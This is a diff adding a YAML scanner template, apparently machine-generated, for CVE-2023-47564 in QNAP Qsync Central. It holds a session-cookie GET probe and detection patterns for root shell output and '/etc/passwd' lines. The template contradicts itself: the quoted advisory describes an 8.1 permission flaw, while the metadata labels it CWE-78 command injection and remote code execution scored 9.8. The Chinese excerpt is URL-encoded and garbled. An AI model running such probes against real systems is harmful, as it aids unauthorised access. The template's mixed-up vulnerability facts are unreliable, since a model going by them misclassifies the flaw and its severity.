@@ -1,0 +1,117 @@
+Id:
+VulnIde: 'vuln-Tss-6008'
+Name: 'Qsync 中央 (CVE-2023-47564)'
+CVEId: 'CVE-2023-47564'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/cgi-bin/qsync/qboxRequest.cgi?sid=yl9osz6l&subfunc=qbox&genQboxDeviceList=1&sort=1'
+    Headers: |-
+      Cookie: NAS_SID=yl9osz6l;
+      User-Agent: Mozilla/5.0 (X11; Linux x86_64; rv:120.0) Gecko/20100101 Firefox/120.0
+      Accept: */*
+      Referer: https://vulnhost.com/cgi-bin/
+      X-Requested-With: XMLHttpRequest
+      Te: trailers
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Qsync 中央 (CVE-2023-47564)
+  
+  【复现要点（语料节选）】
+  %3Ch1%3EUTE-2023-47564%3C/h1%3E
+  %3Cul%3E
+  %3Cli%3E%3Ca href="https://www.qnap.com/en/security-advisory/qsa-24-03"%3Ehttps://www.qnap.com/en/security-advisory/qsa-24-03%3C/a%3E%3C/li%3E
+  %3Cli%3E%3Ca href="https://www.cve.org/CVERecord?id=CVE-2023-47564"%3Ehttps://www.cve.org/CVERecord?id=CVE-2023-47564%3C/a%3E%3C/li%3E
+  %3Cli%3ECVD：3.1/AV：不适用：L/PR：L/UI：不适用：U/C：H/I：H/A：N（8.1）%3C/li%3E
+  %3C/ul%3E
+  %3Cp%3E“据报道，关键资源漏洞的不正确权限分配影响了Qsys Central。如果被利用，该漏洞可能会允许经过验证的用户通过网络读取或修改资源。"%3C/p%3E
+  %3Cp%3E__发现日期：__2023年12月5日%3C/p%3E
+  %3Cp%3E__修复日期：__2024年2月3日%3C/p%3E
+  %3Cp%3E__受影响版本：__Qsys Central 4.4.x、Qsys Central 4.3.x%3C/p%3E
+  %3Cp%3E__固定版本：__Qsys Central 4.4.0.15（2024/01/04）及更高版本、Qsys Central 4.3.0.11（2024/01/11）及更高版本%3C/p%3E
+  %3Cp%3E%3Cstrong%3E总结：%3C/strong%3E%3Cbr%3E
+  在重新进行的pentTest期间，我以低特权用户（此处为user123）的身份访问了QNAP系统。没有有趣的文件，所以我深入挖掘了一点。%3Cbr%3E
+  系统上仅运行Qsys Central应用程序（https://www.qnap.com/en/app_releasenotes/list.php?app_choose=QsyncServer）。%3Cbr%3E
+  首先，我试图找到所有可用用户的列表并检查我的代理历史记录。我偶然发现了端点'/cgi-bin/qsynd/qboxResource.cgi '。%3Cbr%3E
+  此端点显示了有关我当前用户帐户的信息，实际上还显示了我当前会话ID（sid）的信息。%3C/p%3E
+  %3Cp%3E请求如下：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /cgi-bin/qsync/qboxRequest.cgi?sid=60ud018n&_dc=1701766637869
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-11059）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=111059
+  https://github.com/C411e/CVE-2023-47564
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Qsync 中央 (CVE-2023-47564)
+    Description: |
+      【语料描述】Qsync 中央 (CVE-2023-47564)
+      
+      【复现要点（语料节选）】
+      %3Ch1%3EUTE-2023-47564%3C/h1%3E
+      %3Cul%3E
+      %3Cli%3E%3Ca href="https://www.qnap.com/en/security-advisory/qsa-24-03"%3Ehttps://www.qnap.com/en/security-advisory/qsa-24-03%3C/a%3E%3C/li%3E
+      %3Cli%3E%3Ca href="https://www.cve.org/CVERecord?id=CVE-2023-47564"%3Ehttps://www.cve.org/CVERecord?id=CVE-2023-47564%3C/a%3E%3C/li%3E
+      %3Cli%3ECVD：3.1/AV：不适用：L/PR：L/UI：不适用：U/C：H/I：H/A：N（8.1）%3C/li%3E
+      %3C/ul%3E
+      %3Cp%3E“据报道，关键资源漏洞的不正确权限分配影响了Qsys Central。如果被利用，该漏洞可能会允许经过验证的用户通过网络读取或修改资源。"%3C/p%3E
+      %3Cp%3E__发现日期：__2023年12月5日%3C/p%3E
+      %3Cp%3E__修复日期：__2024年2月3日%3C/p%3E
+      %3Cp%3E__受影响版本：__Qsys Central 4.4.x、Qsys Central 4.3.x%3C/p%3E
+      %3Cp%3E__固定版本：__Qsys Central 4.4.0.15（2024/01/04）及更高版本、Qsys Central 4.3.0.11（2024/01/11）及更高版本%3C/p%3E
+      %3Cp%3E%3Cstrong%3E总结：%3C/strong%3E%3Cbr%3E
+      在重新进行的pentTest期间，我以低特权用户（此处为user123）的身份访问了QNAP系统。没有有趣的文件，所以我深入挖掘了一点。%3Cbr%3E
+      系统上仅运行Qsys Central应用程序（https://www.qnap.com/en/app_releasenotes/list.php?app_choose=QsyncServer）。%3Cbr%3E
+      首先，我试图找到所有可用用户的列表并检查我的代理历史记录。我偶然发现了端点'/cgi-bin/qsynd/qboxResource.cgi '。%3Cbr%3E
+      此端点显示了有关我当前用户帐户的信息，实际上还显示了我当前会话ID（sid）的信息。%3C/p%3E
+      %3Cp%3E请求如下：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /cgi-bin/qsync/qboxRequest.cgi?sid=60ud018n&_dc=1701766637869
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-11059）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-11059)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-11059). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
